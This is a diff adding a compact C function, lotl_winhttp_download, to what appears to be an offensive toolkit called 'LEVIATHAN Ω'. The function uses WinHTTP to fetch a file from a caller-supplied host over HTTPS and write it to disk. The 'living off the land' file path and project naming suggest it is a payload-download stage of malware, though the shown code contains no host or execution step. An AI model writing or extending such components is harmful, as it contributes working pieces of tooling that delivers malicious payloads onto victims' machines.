@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — lotl/winhttp_download.c
+#include "../include/leviathan.h"
+int lotl_winhttp_download(const char*u,const char*lp){HINTERNET h=WinHttpOpen(L"Leviathan/Omega",0,0,0,0);wchar_t wh[256];MultiByteToWideChar(CP_ACP,0,u,-1,wh,256);HINTERNET c=WinHttpConnect(h,wh,443,0);HINTERNET r=WinHttpOpenRequest(c,L"GET",L"/",0,0,0,WINHTTP_FLAG_SECURE);WinHttpSendRequest(r,0,0,0,0,0,0);WinHttpReceiveResponse(r,0);u8 b[65536];DWORD rd;HANDLE f=CreateFileA(lp,GENERIC_WRITE,0,0,CREATE_ALWAYS,0,0);if(f!=-1){while(WinHttpReadData(r,b,sizeof(b),&rd)&&rd>0){DWORD w;WriteFile(f,b,rd,&w,0);}CloseHandle(f);}WinHttpCloseHandle(r);WinHttpCloseHandle(c);WinHttpCloseHandle(h);return 1;}
